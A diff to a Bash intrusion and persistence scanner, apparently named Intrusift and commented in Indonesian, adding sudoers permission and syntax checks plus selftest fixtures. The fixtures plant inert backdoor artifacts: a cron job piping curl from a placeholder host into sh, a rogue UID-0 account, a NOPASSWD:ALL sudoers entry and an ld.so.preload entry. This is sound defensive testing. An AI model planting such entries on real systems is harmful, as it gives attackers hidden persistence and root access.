+  mode=$(stat -c '%a' "$f" 2>>"$ERRLOG"); owner=$(stat -c '%u' "$f" 2>>"$ERRLOG")
+  if [[ $mode =~ ^[0-7]{3,4}$ ]]; then
+    w=${mode: -2}
+    if (( (${w:0:1} & 2) || (${w:1:1} & 2) )); then
+      add_finding HIGH persistence "$f" 0 SUDOERS_PERMS "mode=$mode (bisa ditulis non-root)" \
+        "File sudoers bisa ditulis selain root — risiko eskalasi privilege. Rekomendasi admin: chmod 0440 '$f'."
+    elif [[ ${mode: -3} != 440 ]]; then
+      add_finding LOW persistence "$f" 0 SUDOERS_PERMS "mode=$mode" \
+        "Permission sudoers bukan 0440 (visudo: 'bad permissions, should be mode 0440'). Rekomendasi: chmod 0440."
+    fi
+  fi
+  if [[ $owner != 0 && -z "${INTRUSIFT_SELFTEST:-}" ]]; then
+    # (selftest: fixture sysroot milik user uji, bukan sistem nyata — owner check
+    #  tetap aktif pada pemakaian sungguhan, termasuk image mount)
+    add_finding HIGH persistence "$f" 0 SUDOERS_PERMS "owner uid=$owner (bukan root)" \
+      "File sudoers TIDAK dimiliki root — risiko manipulasi. Rekomendasi: chown root:root + chmod 0440."
+  fi
+  return 0
+}
+
+parse_visudo_output() {
+  # parse output `visudo -c` (arg: TEXT [EXITCODE]):
+  #   - 'parsed OK' dan 'bad permissions' diabaikan (permission sudah diperiksa
+  #     sendiri via stat agar bekerja juga pada image/sysroot non-root)
+  #   - syntax/parse error -> MEDIUM SUDOERS_SYNTAX
+  #   - baris error lain ("unknown defaults entry" dst) saat EXITCODE != 0
+  #     -> MEDIUM SUDOERS_SYNTAX (sudo 1.9+ tak selalu memakai kata 'syntax error')
+  local ln f rc=${2:-0}
+  while IFS= read -r ln; do
+    [[ -z "$ln" ]] && continue
+    [[ $ln == *'parsed OK'* || $ln == *'bad permissions'* ]] && continue
+    if [[ $ln == *'syntax error'* || $ln == *'parse error'* ]]; then
+      f=$(printf '%s' "$ln" | grep -oE '/[^ :]+' | head -1)
+      [[ $f == /* ]] || f="$(pfile /etc/sudoers)"
+      add_finding MEDIUM persistence "$f" 0 SUDOERS_SYNTAX "$ln" \
+        "Syntax error di sudoers (visudo) — konfigurasi bisa gagal dimuat/terindikasi diubah. Perbaiki dengan visudo."
+    elif [[ $ln == *'Permission denied'* || $ln == *'not owned'* ]]; then
+      add_finding INFO persistence "process" 0 SUDOERS_SYNTAX "$ln" \
+        "visudo tidak dapat memeriksa sebagian file — jalankan scanner sebagai root untuk validasi penuh."
+    elif (( rc != 0 )); then
+      f=$(printf '%s' "$ln" | grep -oE '/[^ :]+' | head -1)
+      [[ $f == /* ]] || f="$(pfile /etc/sudoers)"
+      add_finding MEDIUM persistence "$f" 0 SUDOERS_SYNTAX "$ln" \
+        "visudo melaporkan masalah sudoers (exit=$rc) — konfigurasi perlu ditinjau/perbaiki dengan visudo."
+    fi
+  done <<< "$1"
+  return 0
+}
+
+_sudoers_validate() {
+  # Validasi syntax via visudo — HANYA sistem live dgn visudo tersedia.
+  if [[ "$SYSROOT" == "/" ]] && command -v visudo >/dev/null 2>&1; then
+    local _vout _vrc=0
+    _vout=$(visudo -c 2>&1) || _vrc=$?
+    parse_visudo_output "$_vout" "$_vrc"
+  else
+    add_finding INFO persistence "$(pfile /etc/sudoers)" 0 SUDOERS_SYNTAX "validasi visudo dilewati" \
+      "Batasan: syntax-check sudoers via visudo hanya pada sistem live (SYSROOT=/) bila visudo tersedia. Permission tetap diperiksa via stat."
+  fi
+  return 0
 }
 
 persist_misc() {
@@ -796,27 +1160,13 @@ persist_misc() {
         "Akun selain root dengan UID 0 — jalur akses root tersembunyi."
     fi
   fi
-  # sudoers NOPASSWD
+  # sudoers: NOPASSWD pada baris AKTIF saja (komentar & #uid dibedakan),
+  # konteks ditinjauan (bukan otomatis malware), permission, validasi syntax.
   local sf
   while IFS= read -r -d '' sf; do
-    mapfile -t HITS < <(grep -H -n -a -E -- 'NOPASSWD' -- "$sf" 2>>"$ERRLOG")
-    local h p ln snip rest
-    for h in "${HITS[@]}"; do
-      p=${h%%:*}; rest=${h#*:}; ln=${rest%%:*}; snip=${rest#*:}
-      add_finding MEDIUM persistence "$p" "$ln" SUDOERS_NOPASSWD "$snip" \
-        "sudo NOPASSWD — verifikasi pemilik entri."
-    done
+    _sudoers_scan_file "$sf"
   done < <(find "$(pfile /etc/sudoers.d)" -maxdepth 1 -type f -print0 2>>"$ERRLOG" ; printf '%s\0' "$(pfile /etc/sudoers)")
-  # sshd_config
-  if [[ -f "$(pfile /etc/ssh/sshd_config)" ]]; then
-    mapfile -t HITS < <(grep -n -i -E -- '^\s*PermitRootLogin\s+(yes|without-password|prohibit-password)' "$(pfile /etc/ssh/sshd_config)" 2>>"$ERRLOG")
-    local h snip
-    for h in "${HITS[@]}"; do
-      snip=${h#*:}
-      add_finding LOW persistence "$(pfile /etc/ssh/sshd_config)" "${h%%:*}" SSHD_ROOT_LOGIN "$snip" \
-        "PermitRootLogin aktif — perkeras bila tidak disengaja."
-    done
-  fi
+  _sudoers_validate
   # file executable/skrip di tmp
   local d f cnt=0
   for d in /tmp /var/tmp /dev/shm; do
@@ -851,6 +1201,7 @@ check_processes() {
 run_persistence() {
   persist_cron
   persist_ssh
+  persist_sshd
   persist_systemd
   persist_misc
   check_processes
@@ -898,6 +1249,20 @@ write_txt() {
     if (( TOTAL_FINDINGS == 0 )); then
       printf 'Tidak ada temuan. Tetap lakukan pemeriksaan berkala.\n\n'
     fi
+
+    printf '================================================================\n'
+    printf ' BATASAN PEMERIKSAAN\n'
+    printf '================================================================\n'
+    printf ' - Persistence: hanya baris AKTIF yang dinilai; komentar (#) di cron,\n'
+    printf '   sudoers, rc.local/init.d, dan sshd_config tidak dilaporkan.\n'
+    printf '   Temuan NOPASSWD / URL berarti PERLU DITINJAU, bukan otomatis malware.\n'
+    printf ' - SSH: analisis tertulis-vs-efektif adalah approximasi first-match\n'
+    printf '   (sshd) + Include inline; blok Match tidak dievaluasi per-koneksi.\n'
+    printf '   Status daemon/listening hanya diperiksa saat SYSROOT=/ (live).\n'
+    printf ' - Sudoers: permission diperiksa via stat (berlaku juga di image mount);\n'
+    printf '   validasi syntax via visudo hanya saat SYSROOT=/ dgn visudo tersedia.\n'
+    printf ' - Scanner ini hanya membaca; tidak mengubah konfigurasi sistem target.\n'
+    printf '================================================================\n'
 
     printf '================================================================\n'
     printf ' LANGKAH TRIASE CEPAT\n'
@@ -1013,6 +1378,40 @@ write_html() {
 }
 
 # ----------------------------------------------------------------------------
+# Verifikasi inventaris aturan: setiap ID yang di-emit kode (add_finding /
+# scan_persist_file) wajib tercantum di daftar --list-rules (RULE_* atau NS_*),
+# dan sebaliknya setiap ID non-signature di daftar wajib dirujuk kode.
+# Mencegah klaim "aturan tidak ada hanya karena tidak masuk daftar".
+# ----------------------------------------------------------------------------
+verify_rule_registry() {
+  load_rules
+  load_nonsig_rules
+  local src=${BASH_SOURCE[0]}
+  local toks id
+  toks=$( { grep -vE '^[[:space:]]*#' "$src" | grep -oE 'add_finding( [^[:space:]]+){5}' | awk '{print $6}';
+            grep -vE '^[[:space:]]*#' "$src" | grep -oE 'scan_persist_file [^[:space:]]+' | awk '{print $2}'; } \
+          | sort -u | grep -E '^[A-Z][A-Z_0-9]+$' || true)
+  local -A KNOWN=()
+  for id in "${RULE_ID[@]}" "${NS_ID[@]}"; do KNOWN[$id]=1; done
+  local bad=()
+  while IFS= read -r id; do
+    [[ -z "$id" ]] && continue
+    [[ -n "${KNOWN[$id]:-}" ]] || bad+=("$id")
+  done <<< "$toks"
+  if (( ${#bad[@]} > 0 )); then
+    errm "ID dipakai kode tapi TIDAK ada di inventaris --list-rules: ${bad[*]}"
+    return 1
+  fi
+  # (tanda "" di bawah mencegah baris ini sendiri cocok dgn marker sed)
+  local stripped; stripped=$(sed "/NSRULES-""BEGIN/,/NSRULES-""END/d" "$src")
+  for id in "${NS_ID[@]}"; do
+    grep -q -- "$id" <<< "$stripped" || { errm "ID $id ada di inventaris tapi tidak dirujuk kode"; return 1; }
+  done
+  okm "Inventaris aturan konsisten dgn kode (${#RULE_ID[@]} signature + ${#NS_ID[@]} non-signature)"
+  return 0
+}
+
+# ----------------------------------------------------------------------------
 # Selftest: fixture inert (if(false)) + sysroot palsu, verifikasi deteksi
 # ----------------------------------------------------------------------------
 selftest() {
@@ -1021,7 +1420,8 @@ selftest() {
   trap 'rm -rf "$t"' EXIT
   mkdir -p "$t/web/uploads" "$t/sys/etc/cron.d" "$t/sys/etc/systemd/system" \
            "$t/sys/root/.ssh" "$t/sys/dev/shm" "$t/sys/tmp" "$t/sys/etc/sudoers.d" \
-           "$t/sys/home/u/.ssh" "$t/out/.work"
+           "$t/sys/home/u/.ssh" "$t/out/.work" \
+           "$t/sys/etc/cron.daily" "$t/sys/etc/cron.weekly" "$t/sys/etc/ssh/sshd_config.d"
 
   cat > "$t/web/clean_index.php" <<'EOF'
 <?php
@@ -1137,12 +1537,145 @@ EOF
   printf 'php_value auto_prepend_file /tmp/x.php\n' > "$t/web/.htaccess"
 
   printf '17 * * * * root curl -fsSL http://example.invalid/e.sh | sh\n' > "$t/sys/etc/crontab"
+  printf '@reboot root /usr/local/bin/watchdog.sh\n' >> "$t/sys/etc/crontab"
   printf '0 2 * * * root /usr/local/bin/backup.sh\n' > "$t/sys/etc/cron.d/backup"
+
+  # --- Regression v1.0.1: komentar vs instruksi aktif ---
+  # URL di KOMENTAR (replika FP man-db) -> TIDAK boleh dilaporkan
+  cat > "$t/sys/etc/cron.d/urlcomment" <<'EOF'
+# cron replika man-db: lihat https://bugs.debian.org/209185
+# curl -fsSL https://example.invalid/x | sh
+# Tanpa instruksi aktif di file ini.
+EOF
+  # URL telanjang pada BARIS AKTIF -> CRON_URL MEDIUM
+  printf '30 3 * * * root /usr/local/bin/sync-portal https://example.invalid/feed\n' > "$t/sys/etc/cron.d/urlactive"
+  # Skrip resmi Debian man-db (verbatim dari paket man-db 2.11.2-2) -> 0 temuan
+  cat > "$t/sys/etc/cron.daily/man-db" <<'MANDB'
+#!/bin/sh
+#
+# man-db cron daily
+
+set -e
+
+if [ -d /run/systemd/system ]; then
+    # Skip in favour of systemd timer.
+    exit 0
+fi
+
+# This should be set by cron, but apparently isn't always; see
+# https://bugs.debian.org/209185.  Add fallbacks so that start-stop-daemon
+# can be found.
+export PATH="$PATH:/usr/local/sbin:/usr/sbin:/sbin"
+
+iosched_idle=
+# Don't try to change I/O priority in a vserver or OpenVZ.
+if ! grep -Eq '(envID|VxID):.*[1-9]' /proc/self/status && \
+   { [ ! -d /proc/vz ] || [ -d /proc/bc ]; }; then
+    iosched_idle='--iosched idle'
+fi
+
+if ! [ -d /var/cache/man ]; then
+    # Recover from deletion, per FHS.
+    install -d -o man -g man -m 0755 /var/cache/man
+fi
+
+# expunge old catman pages which have not been read in a week
+if [ -d /var/cache/man ]; then
+  cd /
+  # shellcheck disable=SC2086
+  start-stop-daemon --start --pidfile /dev/null --startas /bin/sh \
+	--oknodo --chuid man $iosched_idle -- -c \
+	"find /var/cache/man -type f -name '*.gz' -atime +6 -print0 | \
+	 xargs -r0 rm -f"
+fi
+
+# regenerate man database
+if [ -x /usr/bin/mandb ]; then
+    # --pidfile /dev/null so it always starts; mandb isn't really a daemon,
+    # but we want to start it like one.
+    # shellcheck disable=SC2086
+    start-stop-daemon --start --pidfile /dev/null \
+		      --startas /usr/bin/mandb --oknodo --chuid man \
+		      $iosched_idle \
+		      -- --no-purge --quiet
+fi
+
+exit 0
+MANDB
+  cat > "$t/sys/etc/cron.weekly/man-db" <<'MANDBW'
+#!/bin/sh
+#
+# man-db cron weekly
+
+set -e
+
+if [ -d /run/systemd/system ]; then
+    # Skip in favour of systemd timer.
+    exit 0
+fi
+
+# This should be set by cron, but apparently isn't always; see
+# https://bugs.debian.org/209185.  Add fallbacks so that start-stop-daemon
+# can be found.
+export PATH="$PATH:/usr/local/sbin:/usr/sbin:/sbin"
+
+iosched_idle=
+# Don't try to change I/O priority in a vserver or OpenVZ.
+if ! grep -Eq '(envID|VxID):.*[1-9]' /proc/self/status && \
+   { [ ! -d /proc/vz ] || [ -d /proc/bc ]; }; then
+    iosched_idle='--iosched idle'
+fi
+
+if ! [ -d /var/cache/man ]; then
+    # Recover from deletion, per FHS.
+    install -d -o man -g man -m 0755 /var/cache/man
+fi
+
+# regenerate man database
+if [ -x /usr/bin/mandb ]; then
+    # --pidfile /dev/null so it always starts; mandb isn't really a daemon,
+    # but we want to start it like one.
+    # shellcheck disable=SC2086
+    start-stop-daemon --start --pidfile /dev/null \
+		      --startas /usr/bin/mandb --oknodo --chuid man \
+		      $iosched_idle \
+		      -- --quiet
+fi
+
+exit 0
+MANDBW
   printf 'command="/dev/shm/.u" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAItest fixture\n' > "$t/sys/root/.ssh/authorized_keys"
   printf '[Service]\nExecStart=/dev/shm/.x\n' > "$t/sys/etc/systemd/system/sysupdate.service"
   printf '/dev/shm/libx.so\n' > "$t/sys/etc/ld.so.preload"
   printf 'root:x:0:0:root:/root:/bin/bash\nhacker:x:0:0:bd:/root:/bin/bash\n' > "$t/sys/etc/passwd"
   printf 'nobody ALL=(ALL) NOPASSWD:ALL\n' > "$t/sys/etc/sudoers.d/zz"
+  # main sudoers: entri default distro %sudo (replika temuan Cloud Shell #2) -> LOW
+  printf 'root ALL=(ALL:ALL) ALL\n%%sudo\tALL=NOPASSWD: ALL\n#includedir /etc/sudoers.d\n' > "$t/sys/etc/sudoers"
+  # --- Regression v1.0.1: sudoers ---
+  # hanya komentar -> TIDAK boleh ada temuan NOPASSWD
+  printf '# NOPASSWD utk wheel sudah dicabut: # %%wheel ALL=NOPASSWD: ALL\n' > "$t/sys/etc/sudoers.d/commented"
+  chmod 0440 "$t/sys/etc/sudoers.d/commented"
+  # pola default distro -> LOW
+  printf '%%sudo ALL=(ALL:ALL) NOPASSWD:ALL\n' > "$t/sys/etc/sudoers.d/default"
+  chmod 0440 "$t/sys/etc/sudoers.d/default"
+  # pengguna khusus + mode 0666 (bisa ditulis non-root) -> MEDIUM + HIGH perms
+  printf 'backupops ALL=(root) NOPASSWD: /usr/bin/rsync\n' > "$t/sys/etc/sudoers.d/danger"
+  chmod 0666 "$t/sys/etc/sudoers.d/danger"
+  # mode 0644 -> SUDOERS_PERMS LOW ('bad permissions, should be mode 0440')
+  printf 'Defaults env_keep += "SSH_AUTH_SOCK"\n' > "$t/sys/etc/sudoers.d/envs"
+  chmod 0644 "$t/sys/etc/sudoers.d/envs"
+  # #uid (spesifikasi user uid) BUKAN komentar -> harus dilaporkan
+  printf '#0 ALL=(ALL) NOPASSWD: ALL\n' > "$t/sys/etc/sudoers.d/uidspec"
+  chmod 0440 "$t/sys/etc/sudoers.d/uidspec"
+  # --- Regression v1.0.1: sshd tertulis vs efektif ---
+  printf 'PermitRootLogin yes\nPermitEmptyPasswords yes\n' > "$t/sys/etc/ssh/sshd_config.d/10-cloud.conf"
+  cat > "$t/sys/etc/ssh/sshd_config" <<'EOF'
+# Fixture sshd — PermitRootLogin di komentar TIDAK dilaporkan
+# PermitRootLogin yes
+Include /etc/ssh/sshd_config.d/*.conf
+PermitRootLogin prohibit-password
+PermitEmptyPasswords no
+EOF
   printf '#!/bin/sh\nexit 0\n' > "$t/sys/dev/shm/.x"
   chmod 755 "$t/sys/dev/shm/.x"
 
@@ -1153,10 +1686,36 @@ EOF
   OUT_TXT="$OUTDIR/report.txt"; OUT_JSON="$OUTDIR/report.json"
   OUT_CSV="$OUTDIR/report.csv"; OUT_HTML="$OUTDIR/report.html"
   NO_COLOR=1 QUIET=1 FILES_TOTAL=0 DOTCOUNT=0 RECENTCOUNT=0
+  INTRUSIFT_SELFTEST=1   # fixture sysroot milik user uji — lewati temuan owner sudoers
   load_rules
+  if ! verify_rule_registry; then
+    errm "Selftest GAGAL: inventaris --list-rules tidak konsisten dengan kode"
+    return 1
+  fi
   log "selftest: menjalankan mesin deteksi atas fixture..."
   scan_root "$t/web" 0
   run_persistence
+
+  # unit-test parser visudo: output bersih/'bad permissions' diabaikan,
+  # syntax error & error semantik ditangkap (regression SUDOERS_SYNTAX
+  # tanpa butuh visudo terpasang)
+  local _before=$TOTAL_FINDINGS
+  parse_visudo_output $'/etc/sudoers: parsed OK\n/etc/sudoers.d/envs: bad permissions, should be mode 0440' 0
+  if (( TOTAL_FINDINGS != _before )); then
+    errm "Selftest GAGAL: parse_visudo_output salah lapor utk output bersih/bad-permissions"
+    return 1
+  fi
+  parse_visudo_output '>>> /etc/sudoers.d/broken: syntax error near line 3 <<<' 1
+  if (( TOTAL_FINDINGS != _before + 1 )); then
+    errm "Selftest GAGAL: parse_visudo_output tidak menangkap syntax error"
+    return 1
+  fi
+  parse_visudo_output '/etc/sudoers.d/broken2:17: unknown defaults entry "xyz"' 1
+  if (( TOTAL_FINDINGS != _before + 2 )); then
+    errm "Selftest GAGAL: parse_visudo_output tidak menangkap error semantik visudo (exit!=0)"
+    return 1
+  fi
+
   write_txt; write_json; write_csv; write_html
 
   if ! command -v python3 >/dev/null 2>&1; then
@@ -1177,21 +1736,44 @@ required = ['EVAL_INPUT','PARAM_SHELLNAME','EVAL_GENERIC','CMD_INPUT','SYSTEM_ST
             'LD_PRELOAD','PASSWD_UID0','TMP_EXEC','SUDOERS_NOPASSWD',
             'BACKTICK_INPUT','BACKTICK_VAR','HEX_EVAL','MULTILINE_EXEC_INPUT',
             'MULTILINE_DECODE_EXEC','JS_EXEC_INPUT','JS_CHILDPROC','SHELL_DOWNPIPE',
-            'SHELL_REVCONN','ASPX_PROC_REQ','CORR_FULL']
+            'SHELL_REVCONN','ASPX_PROC_REQ','CORR_FULL',
+            # regression v1.0.1
+            'CRON_URL','CRON_REBOOT','SSHD_ROOT_LOGIN','SSHD_ROOT_EFFECTIVE',
+            'SSHD_DAEMON','SSHD_EMPTY_PASSWORDS','SUDOERS_PERMS','SUDOERS_SYNTAX']
 missing = [r for r in required if r not in rules]
 clean_bad = [f for f in d['findings'] if 'clean_index' in f['file'] and f['severity'] in ('CRITICAL','HIGH','MEDIUM')]
+# fixture bersih: skrip man-db asli & file berisi URL di komentar TIDAK boleh dilaporkan
+def hits(sub): return [f for f in d['findings'] if sub in f['file']]
+clean_sys = ['cron.daily/man-db','cron.weekly/man-db','cron.d/urlcomment','sudoers.d/commented']
+fp = {s: hits(s) for s in clean_sys}
 csv_lines = sum(1 for _ in open(os.path.join(out,'report.csv'))) - 1
 html = open(os.path.join(out,'report.html')).read()
 txt = open(os.path.join(out,'report.txt')).read()
 fails = []
 if missing: fails.append('aturan tidak terdeteksi: %s' % missing)
 if clean_bad: fails.append('file bersih terdeteksi: %s' % [f['rule'] for f in clean_bad])
-if csv_lines != d['summary']['total']: fails.append('CSV baris %d != total temuan %d' % (csv_lines, d['summary']['total']))
+for s, h in fp.items():
+    if h: fails.append('fixture bersih dilaporkan: %s -> %s' % (s, sorted({f['rule'] for f in h})))
+# hitungan regression v1.0.1
+cnt = lambda r: sum(1 for f in d['findings'] if f['rule'] == r)
+counts = {r: cnt(r) for r in ['CRON_SUSPICIOUS','CRON_URL','CRON_REBOOT','SSHD_ROOT_LOGIN',
+                              'SSHD_EMPTY_PASSWORDS','SUDOERS_NOPASSWD','SUDOERS_PERMS']}
+if counts['CRON_SUSPICIOUS'] != 1: fails.append('CRON_SUSPICIOUS=%d, harus 1 (hanya crontab curl|sh; komentar man-db tidak)' % counts['CRON_SUSPICIOUS'])
+if counts['CRON_URL'] != 1: fails.append('CRON_URL=%d, harus 1 (URL pada baris aktif)' % counts['CRON_URL'])
+if counts['CRON_REBOOT'] != 1: fails.append('CRON_REBOOT=%d, harus 1' % counts['CRON_REBOOT'])
+if counts['SSHD_ROOT_LOGIN'] != 2: fails.append('SSHD_ROOT_LOGIN=%d, harus 2 (include yes + prohibit-password; komentar tidak terlapor)' % counts['SSHD_ROOT_LOGIN'])
+if counts['SSHD_EMPTY_PASSWORDS'] != 1: fails.append('SSHD_EMPTY_PASSWORDS=%d, harus 1' % counts['SSHD_EMPTY_PASSWORDS'])
+if counts['SUDOERS_NOPASSWD'] != 5: fails.append('SUDOERS_NOPASSWD=%d, harus 5 (sudoers %%sudo, zz, default, danger, uidspec; komentar tidak)' % counts['SUDOERS_NOPASSWD'])
+if counts['SUDOERS_PERMS'] != 4: fails.append('SUDOERS_PERMS=%d, harus 4 (sudoers 644, zz 644, danger 666, envs 644)' % counts['SUDOERS_PERMS'])
+if 'BATASAN PEMERIKSAAN' not in txt: fails.append('TXT tanpa bagian BATASAN PEMERIKSAAN')
 if '<table' not in html or 'viewport' not in html: fails.append('HTML tidak lengkap')
 if 'RINGKASAN' not in txt: fails.append('TXT tidak lengkap')
+if csv_lines != d['summary']['total']: fails.append('CSV baris %d != total temuan %d' % (csv_lines, d['summary']['total']))
 print('  JSON valid          : OK')
 print('  total temuan        : %d (CRITICAL=%d HIGH=%d)' % (d['summary']['total'], d['summary']['CRITICAL'], d['summary']['HIGH']))
 print('  file bersih         : %s' % ('BERSIH' if not clean_bad else 'DILAPOR SALAH'))
+print('  FP man-db/komentar  : %s' % ('TIDAK ADA' if not any(fp.values()) else 'GAGAL: %s' % list(fp)))
+print('  hitungan regression : %s' % counts)
 if fails:
     print('SELFTEST GAGAL:'); [print('  -', x) for x in fails]; sys.exit(1)
 print('SELFTEST LULUS')
